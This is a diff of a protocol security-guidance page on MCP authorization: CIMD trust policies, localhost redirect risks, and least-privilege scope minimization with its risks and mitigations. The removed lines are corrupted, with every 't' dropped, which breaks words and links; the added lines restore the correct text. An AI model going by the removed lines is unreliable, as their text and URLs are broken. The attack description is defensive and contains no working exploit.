-[Localhos Redirec URI Risks](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/securi y-considera ions.md#localhos -redirec -uri-risks)
-in he au horiza ion specifica ion for he coun ermeasures expec ed
-of au horiza ion servers, including displaying addi ional warnings for
-`localhos `-only redirec URIs and clearly displaying he redirec URI
-hos name during au horiza ion.
-
-### CIMD Trus Policies
-
-Au horiza ion servers ha accep 
-[Clien ID Me ada a Documen s](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#clien -id-me ada a-documen s)
-can apply domain-based rus policies o decide which URL-based
-clien IDs o accep :
-
-* Allowlis s for rus ed domains (for pro ec ed servers)
-* Accep any HTTPS `clien _id` (for open servers)
-* Repu a ion checks for unknown domains
-* Res ric ions based on domain age or cer ifica e valida ion
-* Display he CIMD and o her associa ed clien hos names prominen ly
- o preven phishing
-
-Servers main ain full con rol over heir access policies. See
-[Trus Policies](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/securi y-considera ions.md# rus -policies)
-in he au horiza ion specifica ion, along wi h
-[Sec ion 6.4](h ps://www.ie f.org/archive/id/draf -ie f-oau h-clien -id-me ada a-documen -00.h ml#sec ion-6.4)
+[Localhost Redirect URI Risks](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization/security-considerations.md#localhost-redirect-uri-risks)
+in the authorization specification for the countermeasures expected
+of authorization servers, including displaying additional warnings for
+`localhost`-only redirect URIs and clearly displaying the redirect URI
+hostname during authorization.
+### CIMD Trust Policies
+Authorization servers that accept
+[Client ID Metadata Documents](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization/client-registration.md#client-id-metadata-documents)
+can apply domain-based trust policies to decide which URL-based
+client IDs to accept:
+* Allowlists for trusted domains (for protected servers)
+* Accept any HTTPS `client_id` (for open servers)
+* Reputation checks for unknown domains
+* Restrictions based on domain age or certificate validation
+* Display the CIMD and other associated client hostnames prominently
+to prevent phishing
+Servers maintain full control over their access policies. See
+[Trust Policies](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization/security-considerations.md#trust-policies)
+in the authorization specification, along with
+[Section 6.4](https://www.ietf.org/archive/id/draft-ietf-oauth-client-id-metadata-document-00.html#section-6.4)
 and
-[Sec ion 6.8](h ps://www.ie f.org/archive/id/draf -ie f-oau h-clien -id-me ada a-documen -00.h ml#sec ion-6.8)
-of he Clien ID Me ada a Documen specifica ion, for more de ails.
-
-### Scope Minimiza ion
-
-Poor scope design increases oken compromise impac , eleva es user
-fric ion, and obscures audi rails.
-
-#### A ack Descrip ion
-
-An a acker ob ains (via log leakage, memory scraping, or local
-in ercep ion) an access oken carrying broad scopes (`files:*`, `db:*`,
-`admin:*`) ha were gran ed up fron because he MCP server exposed
-every scope in `scopes_suppor ed` and he clien reques ed hem all.
-The oken enables la eral da a access, privilege chaining, and difficul 
-revoca ion wi hou re-consen ing he en ire surface.
-
+[Section 6.8](https://www.ietf.org/archive/id/draft-ietf-oauth-client-id-metadata-document-00.html#section-6.8)
+of the Client ID Metadata Document specification, for more details.
+### Scope Minimization
+Poor scope design increases token compromise impact, elevates user
+friction, and obscures audit trails.
+#### Attack Description
+An attacker obtains (via log leakage, memory scraping, or local
+interception) an access token carrying broad scopes (`files:*`, `db:*`,
+`admin:*`) that were granted up front because the MCP server exposed
+every scope in `scopes_supported` and the client requested them all.
+The token enables lateral data access, privilege chaining, and difficult
+revocation without re-consenting the entire surface.
 #### Risks
-
-* Expanded blas radius: s olen broad oken enables unrela ed
- ool/resource access
-* Higher fric ion on revoca ion: revoking a max-privilege oken disrup s
- all workflows
-* Audi noise: single omnibus scope masks user in en per opera ion
-* Privilege chaining: a acker can immedia ely invoke high-risk ools
- wi hou fur her eleva ion promp s
-* Consen abandonmen : users decline dialogs lis ing excessive scopes
-* Scope infla ion blindness: lack of me rics makes over-broad reques s
- normalised
-
-#### Mi iga ion
-
-Implemen a progressive, leas -privilege scope model:
-
-* Minimal ini ial scope se (e.g., `mcp: ools-basic`) con aining only
- low-risk discovery/read opera ions
-* Incremen al eleva ion via arge ed `WWW-Au hen ica e` `scope="..."`
- challenges when privileged opera ions are firs a emp ed
-* Down-scoping olerance: server should accep reduced scope okens;
- au h server MAY issue a subse of reques ed scopes
-
+* Expanded blast radius: stolen broad token enables unrelated
+tool/resource access
+* Higher friction on revocation: revoking a max-privilege token disrupts
+all workflows
+* Audit noise: single omnibus scope masks user intent per operation
+* Privilege chaining: attacker can immediately invoke high-risk tools
+without further elevation prompts
+* Consent abandonment: users decline dialogs listing excessive scopes
+* Scope inflation blindness: lack of metrics makes over-broad requests
+normalised
+#### Mitigation
+Implement a progressive, least-privilege scope model:
+* Minimal initial scope set (e.g., `mcp:tools-basic`) containing only
+low-risk discovery/read operations
+* Incremental elevation via targeted `WWW-Authenticate` `scope="..."`
+challenges when privileged operations are first attempted
+* Down-scoping tolerance: server should accept reduced scope tokens;
+auth server MAY issue a subset of requested scopes
 Server guidance:
-
-* Emi precise scope challenges; avoid re urning he full ca alog
-* Log eleva ion even s (scope reques ed, gran ed subse ) wi h
- correla ion IDs
-
-Servers have flexibili y in de ermining which scopes o include:
-
-* **Minimum approach**: Include only he scopes required for he
- specific opera ion ha riggered he error.
-* **Recommended approach**: Include he scopes required for he
- curren opera ion along wi h rela ed scopes ha commonly work
- oge her, o reduce he number of s ep-up au horiza ion rounds.
-* **Ex ended approach**: Include he scopes required for he
- curren opera ion, rela ed scopes, and any o her scopes he
- server an icipa es he clien may need in he near fu ure.
-
-The choice depends on he server's assessmen of user experience impac and au horiza ion fric ion.
-
-Clien guidance:
-
-* Begin wi h only baseline scopes (or hose specified by ini ial
- `WWW-Au hen ica e`)
-* Cache recen failures o avoid repea ed eleva ion loops for denied
- scopes
-
-When he ini ial `WWW-Au hen ica e` challenge carries no `scope`
-parame er, he
-[Scope Selec ion S ra egy](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md#scope-selec ion-s ra egy)
-direc s clien s o fall back o reques ing all scopes lis ed in
-`scopes_suppor ed`. This approach accommoda es he general-purpose
-na ure of MCP clien s, which ypically lack domain-specific knowledge
- o make informed decisions abou individual scope selec ion.
-Reques ing all available scopes allows he au horiza ion server and
-end-user o de ermine appropria e permissions during he consen 
-process, minimizing user fric ion while following he principle of
-leas privilege.
-
+* Emit precise scope challenges; avoid returning the full catalog
+* Log elevation events (scope requested, granted subset) with
+correlation IDs
+Servers have flexibility in determining which scopes to include:
+* **Minimum approach**: Include only the scopes required for the
+specific operation that triggered the error.
+* **Recommended approach**: Include the scopes required for the
+current operation along with related scopes that commonly work
+together, to reduce the number of step-up authorization rounds.
+* **Extended approach**: Include the scopes required for the
+current operation, related scopes, and any other scopes the
+server anticipates the client may need in the near future.
+The choice depends on the server's assessment of user experience impact and authorization friction.
+Client guidance:
+* Begin with only baseline scopes (or those specified by initial
+`WWW-Authenticate`)
+* Cache recent failures to avoid repeated elevation loops for denied
+scopes
+When the initial `WWW-Authenticate` challenge carries no `scope`
+parameter, the
+[Scope Selection Strategy](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization.md#scope-selection-strategy)
+directs clients to fall back to requesting all scopes listed in
+`scopes_supported`. This approach accommodates the general-purpose
+nature of MCP clients, which typically lack domain-specific knowledge
+to make informed decisions about individual scope selection.
+Requesting all available scopes allows the authorization server and
+end-user to determine appropriate permissions during the consent
+process, minimizing user friction while following the principle of
+least privilege.
 > [!NOTE]
->
-> Scope accumula ion across opera ions is a clien -side responsibili y. Clien s
-> **SHOULD** compu e he union of previously reques ed scopes and newly
-> challenged scopes when ini ia ing re-au horiza ion, as described in [S ep-Up
-> Au horiza ion
-> Flow](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md#s ep-up-au horiza ion-flow).
-> This allows servers o remain s a eless wi h respec o clien scope se s
-> while ensuring clien s do no lose previously gran ed permissions.
-
+> Scope accumulation across operations is a client-side responsibility. Clients
+> **SHOULD** compute the union of previously requested scopes and newly
+> challenged scopes when initiating re-authorization, as described in [Step-Up
+> Authorization
+> Flow](https://modelcontextprotocol.io/specification/2026-07-28/basic/authorization.md#step-up-authorization-flow).
+> This allows servers to remain stateless with respect to client scope sets
+> while ensuring clients do not lose previously granted permissions.
 > [!NOTE]
->
-> **Hierarchical scopes**: Some au horiza ion servers define scope hierarchies
+> **Hierarchical scopes**: Some authorization servers define scope hierarchies
 > where a broader scope implies narrower ones (for example, an `admin` scope
-> ha subsumes `read`). When accumula ing scopes, he clien 's union may
-> con ain seman ically redundan en ries. For example, a oken previously
-> gran ed a broad scope may be challenged wi h a narrower one i already
-> implies. Clien s need no deduplica e hierarchically; au horiza ion servers
-> ypically normalize such redundancy during oken issuance. Servers, for heir
-> par , mus accoun for hierarchy when deciding whe her a oken is sufficien 
-> for an opera ion, bu his does no affec he scopes hey emi in a
+> that subsumes `read`). When accumulating scopes, the client's union may
+> contain semantically redundant entries. For example, a token previously
+> granted a broad scope may be challenged with a narrower one it already
+> implies. Clients need not deduplicate hierarchically; authorization servers
+> typically normalize such redundancy during token issuance. Servers, for their
+> part, must account for hierarchy when deciding whether a token is sufficient
+> for an operation, but this does not affect the scopes they emit in a
 > challenge.
-
-#### Common Mis akes
-
-* Publishing all possible scopes in `scopes_suppor ed`
+#### Common Mistakes
+* Publishing all possible scopes in `scopes_supported`
 * Using wildcard or omnibus scopes (`*`, `all`, `full-access`)
-* Bundling unrela ed privileges o preemp fu ure promp s
-* Re urning en ire scope ca alog in every challenge
-* Silen scope seman ic changes wi hou versioning
-* Trea ing claimed scopes in oken as sufficien wi hou server-side
- au horiza ion logic
-
-Proper minimiza ion cons rains compromise impac , improves audi 
-clari y, and reduces consen churn.
-
-
-This documen a ion is buil and hos ed on [Min lify](h ps://min lify.com), a developer documen a ion pla form.
+* Bundling unrelated privileges to preempt future prompts
+* Returning entire scope catalog in every challenge
+* Silent scope semantic changes without versioning
+* Treating claimed scopes in token as sufficient without server-side
+authorization logic
+Proper minimization constrains compromise impact, improves audit
+clarity, and reduces consent churn.
+This documentation is built and hosted on [Mintlify](https://mintlify.com), a developer documentation platform.
